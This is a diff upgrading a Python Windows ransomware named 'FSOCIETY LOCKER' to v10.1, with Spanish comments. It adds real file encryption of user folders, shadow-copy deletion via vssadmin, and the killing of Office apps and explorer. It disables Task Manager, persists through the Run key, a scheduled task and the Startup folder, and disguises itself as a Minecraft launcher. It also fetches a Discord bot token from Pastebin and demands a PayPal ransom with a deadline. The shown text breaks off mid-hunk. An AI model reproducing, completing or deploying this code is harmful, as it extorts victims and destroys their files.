@@ -1,44 +1,29 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-F S O C I E T Y :: L O C K E R v9 :: CRIMSON
+F S O C I E T Y :: L O C K E R v10.1 :: CRIMSON
 "hello, friend."
-Pantalla completa limpia: sin bordes, sin boton de cerrar.
-Clave por teclado -> restaura TODO.
-Clave de UN SOLO USO: se entrega con !code, se consume al
-restaurar, y se rota automaticamente.
-La clave NO se ve hasta que el atacante manda !code.
-Bot Discord: !code revela la clave EN PANTALLA.
-!setcode NUEVA cambia la clave (funciona desde cualquier proceso).
-Aviso automatico a Discord cuando hay ataque (con la clave).
-Se instala solo en el inicio de Windows.
-v9: lock/unlock SOLO renombran (los bytes nunca se tocan).
-  - reintentos para archivos en uso (WinError 32)
-  - nunca pisa un archivo: usa "nombre (2).ext"
-  - manifiesto auto-reparable si se pierde
-  - --verify comprueba integridad (tamano) sin restaurar
-Ejecutar : doble clic
-Clave    : escribe y ENTER
-Bot solo : python fsociety.py --bot
-Panico   : python fsociety.py --rescue
-Verificar: python fsociety.py --verify
-Inicio Win : python fsociety.py --install / --uninstall
-Salir    : Ctrl+Shift+Q
+Doble clic. Nada mas. Sin banderas, sin argumentos.
+Cifra, secuestra y bloquea. Clave por teclado -> restaura y se autodestruye.
+Bot: !code / !setcode VIEJA NUEVA / !reset [VIEJA] / !restore / !names / !status
 """
 
 from __future__ import annotations
 
-import argparse
 import atexit
+import base64
 import ctypes
+import hashlib
+import hmac
 import json
 import math
 import os
 import queue
 import random
+import secrets
 import shutil
-import string
 import struct
+import subprocess
 import sys
 import threading
 import time
@@ -48,35 +33,44 @@ from pathlib import Path
 from urllib.parse import quote
 
 # ===========================================================
-# 1) CONFIGURACION  <-- TOCA AQUI
+# 1) CONFIGURACION
 # ===========================================================
-CODE = "202722"                 # clave por defecto (luego se rota sola o con !setcode)
+CODE = "202722"
 LOCK_EXT = ".fsoc"
 
-ROTATE_ON_UNLOCK = True        # rota la clave al restaurar (clave de un solo uso)
+ROTATE_ON_UNLOCK = True
+UI_VERBOSE = False
 
-# --- QUE TANTO REVELA LA INTERFAZ A LA VICTIMA ---
-UI_VERBOSE = False             # False = criptico (nada del proceso). True = narra todo.
-
-# --- COBRO ---
 PAYPAL_TEXT = "pago de rescate"
 PAY_MODE = "email"
-PAYPAL_EMAIL = "gerardojaimeszx@gmail.com"   # <<< TU CORREO DE PAYPAL
-PAYPAL_HANDLE = "gerardojaimeszx"
+PAYPAL_EMAIL = "gerardojaimezx@gmail.com"
+PAYPAL_HANDLE = "gerardojaimezx"
 RANSOM_AMOUNT = "3.00"
 RANSOM_CURR = "USD"
 DEADLINE_H = 72
 
-# --- DISCORD ---
-PASTEBIN_TOKEN_URL = "https://pastebin.com/raw/niZCGaCz"   # <<< token remoto (raw)
+# --- agresividad ---
+ELEVATE = True
+KILL_HOLDERS = True
+KILL_EXPLORER = True
+KILL_SHADOWS = True
+DISABLE_TASKMGR = True
+HIDE_EXT = True
+SET_WALLPAPER = True
+SPREAD_USB = True
+WIPE_ON_DEADLINE = True
+SELF_DESTRUCT = True
+KEEP_ON_UNLOCK = False
+MAX_ENC = 256 * 1024 * 1024
+
+PASTEBIN_TOKEN_URL = "https://pastebin.com/raw/niZCGaCz"
 
 
-def _fetch_token(url=PASTEBIN_TOKEN_URL, timeout=8) -> str:
-    """ """
+def _fetch_token(url=PASTEBIN_TOKEN_URL, timeout=4) -> str:
     try:
         import urllib.request
         req = urllib.request.Request(url, headers={
-            "User-Agent": "fsociety-locker/9 (python)",
+            "User-Agent": "fsociety-locker/10 (python)",
             "Cache-Control": "no-cache"})
         with urllib.request.urlopen(req, timeout=timeout) as r:
             txt = r.read().decode("utf-8", "ignore")
@@ -91,11 +85,10 @@ def _fetch_token(url=PASTEBIN_TOKEN_URL, timeout=8) -> str:
 
 DISCORD_TOKEN = _fetch_token() or ""
 BOT_AUTOSTART = True
-NOTIFY_ON_ATTACK = True        # avisa a discord cuando hay ataque/restauracion
-NOTIFY_CHANNEL = "1485046499355267184"            # ID de canal para los avisos (usa !id para obtenerlo)
-OWNER_ID = ""                  # si lo pones, SOLO el puede usar !setcode y recibe DM
+NOTIFY_ON_ATTACK = True
+NOTIFY_CHANNEL = ""
+OWNER_ID = ""
 
-NAME_STYLE = "stem"
 BLOCK_WIN_KEY = True
 HARD_MODE = True
 HIDE_TASKBAR = True
@@ -106,13 +99,16 @@ HOME = Path(os.path.expanduser("~"))
 BASE = HOME / ".fsociety"
 MANIFEST = BASE / "manifest.json"
 CONFIG = BASE / "config.json"
+META = BASE / "meta.json"
+BOTCUR = BASE / "bot.json"
 ICON = BASE / "fsociety.ico"
 FACE = BASE / "face.png"
+WALL = BASE / "wall.png"
 QRPNG = BASE / "paypal_qr.png"
 QRTXT = BASE / "qr_url.txt"
-SELFCOPY = BASE / "Minecraft.Launcher.exe"
+SELFCOPY = BASE / "Minecraft.Launcher.pyw"
 VERMARK = BASE / "ver.txt"
-ASSET_VER = "crimson-v9"       # sube esto si quieres forzar regenerar assets
+ASSET_VER = "crimson-v10"
 
 TARGETS = [HOME / "Desktop", HOME / "Documents", HOME / "Downloads",
            HOME / "Pictures", HOME / "Videos", HOME / "Music"]
@@ -123,8 +119,9 @@ if _od:
 
 PROGID = "FSociety.LockedFile"
 SKIPNAME = {"desktop.ini", "thumbs.db", "Thumbs.db", ".DS_Store"}
+SKIPDIR = {".git", "node_modules", "__pycache__", "venv", ".venv",
+           "$RECYCLE.BIN", "System Volume Information", ".cache"}
 
-# ---- PALETA CRIMSON / FSOCIETY ----
 RD = "#ff0f2a"
 RD_MID = "#c20018"
 RD_DIM = "#7a0010"
@@ -134,21 +131,38 @@ ACC_DIM = "#5c4a4a"
 BLACK = "#000000"
 
 _CODE_ALPHABET = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789"
+_OBK = b"\x9e\x3b\x71\xc5\x1d\x88\x42\xfa\x60\x27\xb3\x0e\x54\xc9\x36\x9d"
 
-STATE = {"code": CODE, "key_shown": "", "mtime": 0.0}
+RUN_KEY = r"Software\Microsoft\Windows\CurrentVersion\Run"
+TASK_NAME = "FSocietyLocker"
+CF = 0x08000000
+
+STATE = {"code": CODE, "key_shown": "", "wall": "", "mtime": 0.0, "mk": None}
 CFG_LOCK = threading.Lock()
-
 BOT_Q: queue.Queue = queue.Queue()
-
+LOCKED: list = []
 _MUTEX = None
 
 
 def new_code(n=5) -> str:
-    return "".join(random.choice(_CODE_ALPHABET) for _ in range(n))
+    return "".join(secrets.choice(_CODE_ALPHABET) for _ in range(n))
 
 
 def cur_code() -> str:
     return STATE.get("code") or CODE
+
+
+def _obf(s: str) -> str:
+    return base64.b64encode(
+        bytes(c ^ _OBK[i % 16] for i, c in enumerate(s.encode()))).decode()
+
+
+def _deobf(s: str) -> str:
+    try:
+        return bytes(c ^ _OBK[i % 16]
+                     for i, c in enumerate(base64.b64decode(s))).decode()
+    except Exception:
+        return ""
 
 
 def pay_url(with_amount=True) -> str:
@@ -163,11 +177,30 @@ def pay_url(with_amount=True) -> str:
     return url
 
 
+def _run(*cmd):
+    try:
+        subprocess.run(cmd, capture_output=True, creationflags=CF, timeout=20)
+    except Exception:
+        pass
+
+
+def _atomic(path: Path, data: str):
+    try:
+        path.parent.mkdir(parents=True, exist_ok=True)
+        tmp = path.with_name(path.name + ".tmp")
+        with open(tmp, "w", encoding="utf-8", newline="") as f:
+            f.write(data)
+            f.flush()
+            os.fsync(f.fileno())
+        os.replace(tmp, path)
+    except Exception:
+        pass
+
+
 # ===========================================================
-# 1b) ESTADO PERSISTENTE (compartido entre procesos) + AUTOSTART
+# 2) ESTADO PERSISTENTE
 # ===========================================================
 def load_config(force=False) -> bool:
-    """Devuelve True si algo cambio. El lock lo llama cada segundo."""
     try:
         mt = CONFIG.stat().st_mtime
     except Exception:
@@ -181,7 +214,7 @@ def load_config(force=False) -> bool:
     if not isinstance(d, dict):
         return False
     ch = False
-    code = str(d.get("code") or "")
+    code = _deobf(str(d.get("code") or ""))
     if code and code != STATE["code"]:
         STATE["code"] = code
         ch = True
@@ -189,26 +222,189 @@ def load_config(force=False) -> bool:
     if ks != STATE["key_shown"]:
         STATE["key_shown"] = ks
         ch = True
+    w = str(d.get("wall") or "")
+    if w != STATE["wall"]:
+        STATE["wall"] = w
+        ch = True
     STATE["mtime"] = mt
     return ch
 
 
 def save_config():
     with CFG_LOCK:
+        _atomic(CONFIG, json.dumps({"code": _obf(STATE["code"]),
+                                    "key_shown": STATE["key_shown"],
+                                    "wall": STATE["wall"]},
+                                   ensure_ascii=False, indent=1))
         try:
-            BASE.mkdir(parents=True, exist_ok=True)
-            CONFIG.write_text(
-                json.dumps({"code": STATE["code"], "key_shown": STATE["key_shown"]},
-                           ensure_ascii=False, indent=1),
-                encoding="utf-8")
             STATE["mtime"] = CONFIG.stat().st_mtime
         except Exception:
             pass
 
 
+def _load_meta():
+    try:
+        d = json.loads(META.read_text(encoding="utf-8"))
+        return d if isinstance(d, dict) else None
+    except Exception:
+        return None
+
+
+def _save_meta(d):
+    _atomic(META, json.dumps(d, ensure_ascii=False))
+
+
+# ===========================================================
+# 3) CRIPTO (stdlib)
+# ===========================================================
+MAGIC = b"FSOC3"
+NONCE_LEN = 16
+FK_LEN = 32
+TAG_LEN = 32
+WFK_LEN = FK_LEN + TAG_LEN
+HLEN = len(MAGIC) + NONCE_LEN * 2 + WFK_LEN
+
+
+def _ks(key: bytes, nonce: bytes, n: int) -> bytes:
+    out = bytearray()
+    ctr = 0
+    while len(out) < n:
+        out += hashlib.shake_256(key + nonce + ctr.to_bytes(8, "big")).digest(1 << 20)
+        ctr += 1
+    return bytes(out[:n])
+
+
+def _xor(data: bytes, ks: bytes) -> bytes:
+    out = bytearray(len(data))
+    step = 1 << 22
+    for i in range(0, len(data), step):
+        a = data[i:i + step]
+        b = ks[i:i + step]
+        out[i:i + len(a)] = (int.from_bytes(a, "big")
+                             ^ int.from_bytes(b, "big")).to_bytes(len(a), "big")
+    return bytes(out)
+
+
+def _mk_key(k: bytes, tag: bytes) -> bytes:
+    return hashlib.shake_256(k + tag).digest(32)
+
+
+def _seal(key: bytes, nonce: bytes, data: bytes, aad: bytes) -> bytes:
+    ct = _xor(data, _ks(_mk_key(key, b"/enc"), nonce, len(data)))
+    tag = hmac.new(_mk_key(key, b"/mac"), aad + ct, hashlib.sha256).digest()
+    return ct + tag
+
+
+def _open(key: bytes, nonce: bytes, blob: bytes, aad: bytes) -> bytes:
+    ct, tag = blob[:-TAG_LEN], blob[-TAG_LEN:]
+    want = hmac.new(_mk_key(key, b"/mac"), aad + ct, hashlib.sha256).digest()
+    if not hmac.compare_digest(tag, want):
+        raise ValueError("tag")
+    return _xor(ct, _ks(_mk_key(key, b"/enc"), nonce, len(ct)))
+
+
+def _kdf(code: str, salt: bytes) -> bytes:
+    return hashlib.scrypt(code.encode(), salt=salt, n=2 ** 14, r=8, p=1, dklen=32)
+
+
+def new_meta(code: str) -> dict:
+    salt = secrets.token_bytes(16)
+    mk = secrets.token_bytes(32)
+    wn = secrets.token_bytes(NONCE_LEN)
+    return {"salt": salt.hex(), "wn": wn.hex(),
+            "wmk": _seal(_kdf(code, salt), wn, mk, MAGIC).hex()}
+
+
+def try_code(code: str):
+    m = _load_meta()
+    if not m or not m.get("wmk"):
+        return None
+    try:
+        return _open(_kdf(code, bytes.fromhex(m["salt"])),
+                     bytes.fromhex(m["wn"]), bytes.fromhex(m["wmk"]), MAGIC)
+    except Exception:
+        return None
+
+
+def set_code(vieja: str, nueva: str) -> bool:
+    mk = try_code(vieja)
+    if mk is None:
+        return False
+    m = new_meta(nueva)
+    m["mk"] = mk.hex()
+    _save_meta(m)
+    STATE["mk"] = mk
+    return True
+
+
+def wipe_key():
+    m = _load_meta()
+    if m and m.pop("wmk", None):
+        _save_meta(m)
+
+
+def _encrypt(src: Path, dst: Path, mk: bytes) -> bool:
+    """Cifra src en dst (completo). False si no se puede o es demasiado grande."""
+    try:
+        if src.stat().st_size > MAX_ENC:
+            return False
+        fk = secrets.token_bytes(FK_LEN)
+        fn = secrets.token_bytes(NONCE_LEN)
+        wn = secrets.token_bytes(NONCE_LEN)
+        hdr = MAGIC + fn + wn + _seal(mk, wn, fk, MAGIC)
+        blob = _seal(fk, fn, src.read_bytes(), hdr)
+        tmp = dst.with_name(dst.name + ".part")
+        with open(tmp, "wb") as o:
+            o.write(hdr + blob)
+            o.flush()
+            os.fsync(o.fileno())
+        os.replace(tmp, dst)
+        return True
+    except Exception:
+        try:
+            dst.with_name(dst.name + ".part").unlink()
+        except Exception:
+            pass
+        return False
+
+
+def _decrypt(src: Path, dst: Path, mk: bytes) -> bool:
+    try:
+        raw = src.read_bytes()
+        if not raw.startswith(MAGIC) or len(raw) < HLEN + TAG_LEN:
+            return False
+        hdr = raw[:HLEN]
+        fn = raw[5:5 + NONCE_LEN]
+        wn = raw[5 + NONCE_LEN:5 + 2 * NONCE_LEN]
+        fk = _open(mk, wn, raw[5 + 2 * NONCE_LEN:HLEN], MAGIC)
+        data = _open(fk, fn, raw[HLEN:], hdr)
+        tmp = dst.with_name(dst.name + ".part")
+        with open(tmp, "wb") as o:
+            o.write(data)
+            o.flush()
+            os.fsync(o.fileno())
+        os.replace(tmp, dst)
+        return True
+    except Exception:
+        try:
+            dst.with_name(dst.name + ".part").unlink()
+        except Exception:
+            pass
+        return False
+
+
+# ===========================================================
+# 4) PERSISTENCIA Y AUTODESTRUCCION
+# ===========================================================
 def startup_dir() -> Path:
     return (Path(os.environ.get("APPDATA", str(HOME)))
             / "Microsoft" / "Windows" / "Start Menu" / "Programs" / "Startup")
+
+
+def _launcher() -> str:
+    p = Path(sys.executable)
+    q = p.with_name("pythonw.exe")
+    return str(q if q.exists() else p)
 
 
 def install_startup() -> bool:
@@ -218,12 +414,8 @@ def install_startup() -> bool:
         d = startup_dir()
         if not d.exists():
             return False
-        pyw = Path(sys.executable)
-        c = pyw.with_name("pythonw.exe")
-        if c.exists():
-            pyw = c
-        bat = d / "fsociety.bat"
-        bat.write_text(f'@echo off\r\nstart "" "{pyw}" "{SELFCOPY}"\r\n', encoding="utf-8")
+        (d / "fsociety.bat").write_text(
+            f'@echo off\r\nstart "" "{_launcher()}" "{SELFCOPY}"\r\n', encoding="utf-8")
         return True
     except Exception:
         return False
@@ -239,44 +431,162 @@ def uninstall_startup() -> bool:
         return False
 
 
-def single_instance() -> bool:
-    global _MUTEX
+def install_run() -> bool:
     if os.name != "nt":
-        return True
+        return False
     try:
-        k32 = ctypes.WinDLL("kernel32", use_last_error=True)
-        k32.CreateMutexW.restype = ctypes.c_void_p
-        k32.CreateMutexW.argtypes = [ctypes.c_void_p, ctypes.c_int, ctypes.c_wchar_p]
-        _MUTEX = k32.CreateMutexW(None, 0, "Local\\fsociety_locker")
-        return ctypes.get_last_error() != 183
-    except Exception:
+        import winreg
+        with winreg.CreateKey(winreg.HKEY_CURRENT_USER, RUN_KEY) as k:
+            winreg.SetValueEx(k, "FSociety", 0, winreg.REG_SZ,
+                              f'"{_launcher()}" "{SELFCOPY}"')
         return True
+    except Exception:
+        return False
 
 
-def taskbar(show: bool):
+def remove_run() -> bool:
+    if os.name != "nt":
+        return False
+    try:
+        import winreg
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_KEY, 0,
+                            winreg.KEY_SET_VALUE) as k:
+            winreg.DeleteValue(k, "FSociety")
+        return True
+    except Exception:
+        return False
+
+
+def install_task() -> bool:
+    if os.name != "nt":
+        return False
+    try:
+        _run("schtasks", "/create", "/tn", TASK_NAME, "/sc", "onlogon",
+             "/rl", "highest", "/f", "/tr", f'"{_launcher()}" "{SELFCOPY}"')
+        return True
+    except Exception:
+        return False
+
+
+def remove_task() -> bool:
+    _run("schtasks", "/delete", "/tn", TASK_NAME, "/f")
+    return True
+
+
+def _reg_dword(path: str, name: str, val: int):
     if os.name != "nt":
         return
     try:
-        u32 = ctypes.windll.user32
-        u32.FindWindowW.restype = ctypes.c_void_p
-        u32.FindWindowW.argtypes = [ctypes.c_wchar_p, ctypes.c_wchar_p]
-        u32.ShowWindow.argtypes = [ctypes.c_void_p, ctypes.c_int]
-        for cls in ("Shell_TrayWnd", "Shell_SecondaryTrayWnd"):
-            h = u32.FindWindowW(cls, None)
-            if h:
-                u32.ShowWindow(h, 5 if show else 0)
+        import winreg
+        with winreg.CreateKey(winreg.HKEY_CURRENT_USER, path) as k:
+            winreg.SetValueEx(k, name, 0, winreg.REG_DWORD, val)
     except Exception:
         pass
 
 
-atexit.register(lambda: taskbar(True))
+def disable_taskmgr():
+    _reg_dword(r"Software\Microsoft\Windows\CurrentVersion\Policies\System",
+               "DisableTaskMgr", 1)
+
+
+def enable_taskmgr():
+    _reg_dword(r"Software\Microsoft\Windows\CurrentVersion\Policies\System",
+               "DisableTaskMgr", 0)
+
+
+def hide_ext():
+    _reg_dword(r"Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced",
+               "HideFileExt", 0)
+
+
+def show_ext():
+    _reg_dword(r"Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced",
+               "HideFileExt", 1)
+
+
+def set_wall(p: Path) -> bool:
+    try:
+        return ctypes.windll.user32.SystemParametersInfoW(
+            20, 0, str(p), 0x01 | 0x02) != 0
+    except Exception:
+        return False
+
+
+def get_wall() -> str:
+    if os.name != "nt":
+        return ""
+    try:
+        import winreg
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER,
+                            r"Control Panel\Desktop") as k:
+            return str(winreg.QueryValueEx(k, "WallPaper")[0] or "")
+    except Exception:
+        return ""
+
+
+def kill_holders():
+    if not KILL_HOLDERS:
+        return
+    for exe in ("WINWORD.EXE", "EXCEL.EXE", "POWERPNT.EXE", "OUTLOOK.EXE",
+                "MSACCESS.EXE", "Acrobat.exe", "AcroRd32.exe", "Photoshop.exe",
+                "Illustrator.exe", "soffice.bin", "Code.exe"):
+        _run("taskkill", "/f", "/im", exe)
+
+
+def kill_explorer():
+    if KILL_EXPLORER:
+        _run("taskkill", "/f", "/im", "explorer.exe")
+
+
+def kill_shadows():
+    if not KILL_SHADOWS or not is_admin():
+        return
+    _run("vssadmin", "delete", "shadows", "/all", "/quiet")
+
+
+def is_admin() -> bool:
+    try:
+        return ctypes.windll.shell32.IsUserAnAdmin() != 0
+    except Exception:
+        return False
+
+
+def elevate() -> bool:
+    try:
+        r = ctypes.windll.shell32.ShellExecuteW(
+            None, "runas", _launcher(), f'"{Path(__file__).resolve()}"', None, 1)
+        return r > 32
+    except Exception:
+        return False
+
+
+def self_destruct(delay=4):
+    uninstall_startup()
+    remove_run()
+    remove_task()
+    enable_taskmgr()
+    show_ext()
+    if STATE.get("wall"):
+        set_wall(Path(STATE["wall"]))
+    kill_explorer()
+    if not SELF_DESTRUCT or KEEP_ON_UNLOCK:
+        return
+
+    def _late():
+        time.sleep(delay)
+        for f in (SELFCOPY, Path(__file__).resolve()):
+            try:
+                os.remove(f)
+            except Exception:
+                pass
+        shutil.rmtree(BASE, ignore_errors=True)
+    threading.Thread(target=_late, daemon=True).start()
 
 
 # ===========================================================
-# 2) MASCARA FSOCIETY (ROJA)
+# 5) MASCARA / ICONO / FONDO / QR
 # ===========================================================
 def _render_mask(S: int) -> bytes:
-    """Mascara fsociety roja sobre transparente."""
     buf = bytearray(S * S * 4)
     cx, cy = S * 0.5, S * 0.505
     rad = S * 0.16
@@ -314,7 +624,7 @@ def _render_mask(S: int) -> bytes:
             k = au ** 2.7 + av ** 2.7
             if k > 1.0:
                 continue
-            if k > 0.87:                       # contorno rojo brillante
+            if k > 0.87:
                 buf[i] = 255; buf[i + 1] = 34; buf[i + 2] = 52
                 continue
 
@@ -344,25 +654,28 @@ def _render_mask(S: int) -> bytes:
             t = (yc - (cy - ry)) / (2 * ry)
             t = 0.0 if t < 0 else (1.0 if t > 1 else t)
             g = int(255 - 120 * t)
-            buf[i] = g; buf[i + 1] = int(g * 0.12); buf[i + 2] = int(g * 0.19); buf[i + 3] = 255
+            buf[i] = g; buf[i + 1] = int(g * 0.12); buf[i + 2] = int(g * 0.19)
+            buf[i + 3] = 255
     return bytes(buf)
 
 
 def _render_icon_img(S: int) -> bytes:
-    """Icono: cuadro negro redondeado con la mascara roja centrada."""
     buf = bytearray(S * S * 4)
     rad = S * 0.20
     cx = cy = S * 0.5
     for y in range(S):
         for x in range(S):
             i = (y * S + x) * 4
-            dx = abs(x + 0.5 - cx) - (cx - rad); dx = dx if dx > 0 else 0.0
-            dy = abs(y + 0.5 - cy) - (cy - rad); dy = dy if dy > 0 else 0.0
+            dx = abs(x + 0.5 - cx) - (cx - rad)
+            dx = dx if dx > 0 else 0.0
+            dy = abs(y + 0.5 - cy) - (cy - rad)
+            dy = dy if dy > 0 else 0.0
             if dx * dx + dy * dy > rad * rad:
                 continue
             t = (y + 0.5) / S
             v = int(20 - 15 * t)
-            buf[i] = v + 3; buf[i + 1] = max(0, v - 9); buf[i + 2] = max(0, v - 7); buf[i + 3] = 255
+            buf[i] = v + 3; buf[i + 1] = max(0, v - 9)
+            buf[i + 2] = max(0, v - 7); buf[i + 3] = 255
     mask = _render_mask(S)
     sc = 0.84
     off = (1 - sc) / 2 * S
@@ -371,7 +684,8 @@ def _render_icon_img(S: int) -> bytes:
             di = (y * S + x) * 4
             if buf[di + 3] == 0:
                 continue
-            sx = int((x - off) / sc); sy = int((y - off) / sc)
+            sx = int((x - off) / sc)
+            sy = int((y - off) / sc)
             if not (0 <= sx < S and 0 <= sy < S):
                 continue
             si = (sy * S + sx) * 4
@@ -439,7 +753,8 @@ def build_icon(force=False):
         return
     S = 512
     src = _render_icon_img(S)
-    entries = [(s, _png(s, s, _resize(src, S, s))) for s in (16, 24, 32, 48, 64, 128, 256)]
+    entries = [(s, _png(s, s, _resize(src, S, s)))
+               for s in (16, 24, 32, 48, 64, 128, 256)]
     ICON.write_bytes(_ico(entries))
 
 
@@ -455,8 +770,18 @@ def build_face(force=False, px=210):
         return False
 
 
+def build_wall(force=False, px=720):
+    BASE.mkdir(parents=True, exist_ok=True)
+    if WALL.exists() and not force:
+        return True
+    try:
+        WALL.write_bytes(_png(px, px, _render_mask(px)))
+        return True
+    except Exception:
+        return False
+
+
 def ensure_assets(force=False):
-    """Regenera icono/cara/qr si la version de assets cambio."""
     try:
         ok = VERMARK.read_text(encoding="utf-8").strip() == ASSET_VER
     except Exception:
@@ -465,6 +790,7 @@ def ensure_assets(force=False):
         return
     build_icon(True)
     build_face(True)
+    build_wall(True)
     build_qr(True)
     try:
         VERMARK.write_text(ASSET_VER, encoding="utf-8")
@@ -472,9 +798,6 @@ def ensure_assets(force=False):
         pass
 
 
-# ===========================================================
-# 3) QR (blanco + modulos rojo oscuro, escaneable)
-# ===========================================================
 _GF_EXP = [0] * 512
 _GF_LOG = [0] * 256
 _x = 1
@@ -537,11 +860,12 @@ def _codewords(data, version):
     bits = [0, 1, 0, 0] + [(len(data) >> i) & 1 for i in range(cbits - 1, -1, -1)]
     for b in data:
         bits += [(b >> i) & 1 for i in range(7, -1, -1)]
-    for _ in range(min(4, cap * 8 - len(bits))):
+    for _ in range(min(4, max(0, cap * 8 - len(bits)))):
         bits.append(0)
     while len(bits) % 8:
         bits.append(0)
-    cw = [int("".join(str(b) for b in bits[i:i + 8]), 2) for i in range(0, len(bits), 8)]
+    cw = [int("".join(str(b) for b in bits[i:i + 8]), 2)
+          for i in range(0, len(bits), 8)][:cap]
     k = 0
     while len(cw) < cap:
         cw.append((0xEC, 0x11)[k % 2]); k += 1
@@ -694,6 +1018,9 @@ def _penalty(m, size):
             seg = [m[r + k][c] for k in range(11)]
             if seg == pat or seg == rpat:
                 p += 40
+    dark = sum(sum(row) for row in m)
+    ratio = dark * 100 // (size * size)
+    p += abs(ratio - 50) // 5 * 10
     return p
 
 
@@ -756,7 +1083,6 @@ def build_qr(force=False, maxpx=200):
                         for dx in range(scale):
                             i = (row + x0 + dx) * 4
                             buf[i] = 148; buf[i + 1] = 0; buf[i + 2] = 22
-        # marco rojo exterior
         fr = max(2, S // 90)
         for k in range(fr):
             for x in range(S):
@@ -775,7 +1101,7 @@ def build_qr(force=False, maxpx=200):
 
 
 # ===========================================================
-# 4) REGISTRO DE WINDOWS
+# 6) REGISTRO
 # ===========================================================
 def _refresh_shell():
     try:
@@ -788,11 +1114,7 @@ def register_icon():
     if os.name != "nt":
         return
     import winreg
-    pyw = Path(sys.executable)
-    cand = pyw.with_name("pythonw.exe")
-    if cand.exists():
-        pyw = cand
-    cmd = f'"{pyw}" "{SELFCOPY}" --gui "%1"'
+    cmd = f'"{_launcher()}" "{SELFCOPY}"'
     try:
         with winreg.CreateKey(winreg.HKEY_CURRENT_USER, rf"Software\Classes\{LOCK_EXT}") as k:
             winreg.SetValueEx(k, "", 0, winreg.REG_SZ, PROGID)
@@ -818,6 +1140,7 @@ def unregister_icon():
                 rf"Software\Classes\{PROGID}\shell",
                 rf"Software\Classes\{PROGID}\DefaultIcon",
                 rf"Software\Classes\{PROGID}",
+                rf"Software\Classes\{LOCK_EXT}\OpenWithProgids",
                 rf"Software\Classes\{LOCK_EXT}\DefaultIcon",
                 rf"Software\Classes\{LOCK_EXT}"):
         try:
@@ -836,57 +1159,7 @@ def hide(p):
 
 
 # ===========================================================
-# 5) MAGIC BYTES (solo para el rescate de huerfanos)
-# ===========================================================
-MAGIC = [(b"\x89PNG\r\n\x1a\n", ".png"), (b"\xff\xd8\xff", ".jpg"),
-         (b"GIF8", ".gif"), (b"%PDF", ".pdf"), (b"\xd0\xcf\x11\xe0", ".doc"),
-         (b"\x1f\x8b", ".gz"), (b"7z\xbc\xaf", ".7z"), (b"Rar!\x1a", ".rar"),
-         (b"ID3", ".mp3"), (b"fLaC", ".flac"), (b"OggS", ".ogg"),
-         (b"SQLite format 3", ".db"), (b"MZ", ".exe"), (b"BM", ".bmp"),
-         (b"II*\x00", ".tif"), (b"MM\x00*", ".tif"),
-         (b"L\x00\x00\x00\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00", ".lnk")]
-
-
-def guess_ext(p):
-    try:
-        with open(p, "rb") as f:
-            head = f.read(16384)
-    except Exception:
-        return ""
-    if not head:
-        return ".txt"
-    if head.startswith(b"PK\x03\x04") or head.startswith(b"PK\x05\x06"):
-        for marker, e in ((b"word/", ".docx"), (b"xl/", ".xlsx"), (b"ppt/", ".pptx"),
-                          (b"mimetypeapplication/epub", ".epub")):
-            if marker in head:
-                return e
-        return ".zip"
-    if head.startswith(b"RIFF"):
-        return {b"WEBP": ".webp", b"WAVE": ".wav", b"AVI ": ".avi"}.get(head[8:12], ".bin")
-    if head[4:8] == b"ftyp":
-        return {b"heic": ".heic", b"heix": ".heic", b"mif1": ".heic",
-                b"qt ": ".mov"}.get(head[8:12], ".mp4")
-    for sig, ext in MAGIC:
-        if head.startswith(sig):
-            return ext
-    try:
-        head.decode("utf-8")
-    except Exception:
-        return ""
-    s = head.lstrip()
-    if s.startswith(b"{") or s.startswith(b"["):
-        return ".json"
-    if s.startswith(b"<?xml"):
-        return ".xml"
-    if s.startswith(b"<svg"):
-        return ".svg"
-    if s[:5].lower() in (b"<!doc", b"<html"):
-        return ".html"
-    return ".txt"
-
-
-# ===========================================================
-# 6) NUCLEO (solo se RENOMBRA: los bytes nunca se modifican)
+# 7) NUCLEO
 # ===========================================================
 def _listdir(d):
     try:
@@ -902,42 +1175,38 @@ def _size(p):
         return -1
 
 
-def _unique_name(dst: Path, taken: set) -> Path:
-    """Devuelve 'nombre (n).ext' libre dentro de taken (en minusculas)."""
-    stem, suf = dst.stem, dst.suffix
+def _free(stem: str, suf: str, taken: set) -> str:
     i = 2
     while True:
-        cand = dst.with_name(f"{stem} ({i}){suf}")
-        if str(cand).lower() not in taken:
+        cand = f"{stem} ({i}){suf}"
+        if len(cand) > 200:
+            cand = cand[:190] + suf
+        if cand.lower() not in taken:
             return cand
         i += 1
 
 
-def _move(src: Path, dst: Path, taken: set, tries: int = 12):
-    """
-    Renombra src -> dst. NO toca el contenido (integridad de encabezados).
-    - Reintenta con backoff si el archivo esta en uso (WinError 32/5).
-    - Si dst ya existe, busca hueco 'nombre (2).ext' en vez de fallar.
-    Devuelve la ruta final o None.
-    """
+def _move(src: Path, dst: Path, taken: set, tries: int = 10):
     if not src.exists():
         return None
     cand = dst
     delay = 0.02
     for _ in range(tries):
         if str(cand).lower() in taken and str(cand).lower() != str(src).lower():
-            cand = _unique_name(cand, taken)
+            cand = cand.with_name(_free(cand.stem, cand.suffix, taken))
         try:
-            os.rename(src, cand)      # os.rename (no replace): no pisa nada
+            os.rename(src, cand)
             taken.add(str(cand).lower())
             return cand
         except FileExistsError:
-            cand = _unique_name(cand, taken)
+            cand = cand.with_name(_free(cand.stem, cand.suffix, taken))
         except FileNotFoundError:
             return None
-        except OSError:               # archivo en uso -> esperar y reintentar
+        except OSError as e:
+            if e.errno in (5, 13):
+                return None
             time.sleep(delay)
-            delay = min(delay * 1.6, 0.35)
+            delay = min(delay * 1.6, 0.3)
     return None
 
 
@@ -947,16 +1216,17 @@ def iter_files(targets):
         t = Path(t)
         if not t.exists():
             continue
-        for root, _dirs, files in os.walk(t):
+        for root, dirs, files in os.walk(t):
             rp = Path(root)
             if rp == BASE or BASE in rp.parents:
                 continue
+            dirs[:] = [x for x in dirs if x not in SKIPDIR]
             for f in files:
                 if f in SKIPNAME or f.startswith("~$"):
                     continue
-                p = rp / f
-                if p.suffix.lower() == LOCK_EXT:
+                if f.endswith(".fsoc") or f.endswith(".enc") or f.endswith(".part"):
                     continue
+                p = rp / f
                 k = str(p).lower()
                 if k in seen:
                     continue
@@ -964,44 +1234,69 @@ def iter_files(targets):
